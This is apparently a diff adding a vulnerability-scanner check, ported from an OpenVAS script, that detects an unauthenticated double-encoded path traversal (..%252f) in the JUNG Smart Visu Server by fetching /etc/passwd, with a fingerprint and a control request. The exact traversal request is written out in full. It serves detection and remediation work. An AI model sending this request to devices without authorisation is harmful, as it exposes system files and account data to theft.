@@ -1,0 +1,103 @@
+# JUNG Smart Visu Server — double-encoded path traversal (file read)
+#
+# The JUNG Smart Visu Server web interface decodes the path of /SV-Home/ twice, so ..%252f sequences climb out of
+# the web root and any file of the appliance can be read without authentication.
+#
+# Detection (QoD 75, read-only):
+#   1. GET /start/index must show <title>JUNG - Smart Visu Server</title> (fingerprint).
+#   2. Raw HTTP/1.0 GET /SV-Home//..%252f..%252f..%252f..%252f..%252f..%252fetc/passwd must return a passwd line (root:...:0:0).
+#   3. Control: the same request for a random file name under etc/ must not return one, so a server that answers
+#      every request with the same page is discarded.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_jung_smart_visu_mult_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: absent-file control.
+uid: 9319237d-fa95-40b4-893a-0be51f07a719
+name: "JUNG Smart Visu Server path traversal"
+description: |
+  The web interface of the JUNG Smart Visu Server decodes the path of /SV-Home/ requests twice, so ..%252f
+  sequences climb out of the web root and any file of the device can be read by an unauthenticated client.
+
+  This check requests /start/index and requires the "JUNG - Smart Visu Server" page title. It then sends a
+  raw request for /SV-Home/ followed by ..%252f sequences and etc/passwd, so the encoding reaches the server
+  unchanged. The issue is reported when the reply holds a passwd line and a request for a random non-existent
+  file returns none. Nothing is written to the target.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [jung, smart-visu-server, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2017/gb_jung_smart_visu_mult_vuln.nasl (GPL-2.0-only)
+  - "https://www.jung.de/"
+
+steps:
+  - id: init-fp
+    action: set_var
+    var_name: fp
+    var_value: {status: 0, body: ""}
+
+  - id: init-passwd
+    action: set_var
+    var_name: passwd
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: fingerprint
+    action: http_request
+    method: GET
+    path: "/start/index"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: fp
+
+  - id: ctl-name
+    action: script
+    store_as: ctl_name
+    code: '"noctis" + rand_hex(6)'
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /SV-Home//..%252f..%252f..%252f..%252f..%252f..%252fetc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "fp.status == 200 && stridx(fp.body, \"<title>JUNG - Smart Visu Server</title>\") >= 0"
+    store_as: passwd
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /SV-Home//..%252f..%252f..%252f..%252f..%252f..%252fetc/{{ctl_name}} HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "fp.status == 200 && stridx(fp.body, \"<title>JUNG - Smart Visu Server</title>\") >= 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b);
+      #{ ok: passwd.connected && ctl.connected && hit.call(txt.call(passwd)) && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "JUNG Smart Visu Server path traversal"
+        description: "A request for /SV-Home/ with double-encoded ../ sequences returned a passwd line on a JUNG Smart Visu Server, while a request for a non-existent file returned nothing of the kind: any file of the device can be read without authentication."
+        remediation: "Update the JUNG Smart Visu Server to a release that fixes the path handling, and do not expose its web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /SV-Home//..%252f..%252f..%252f..%252f..%252f..%252fetc/passwd returned a passwd line; a random non-existent file did not"
+      stop: true
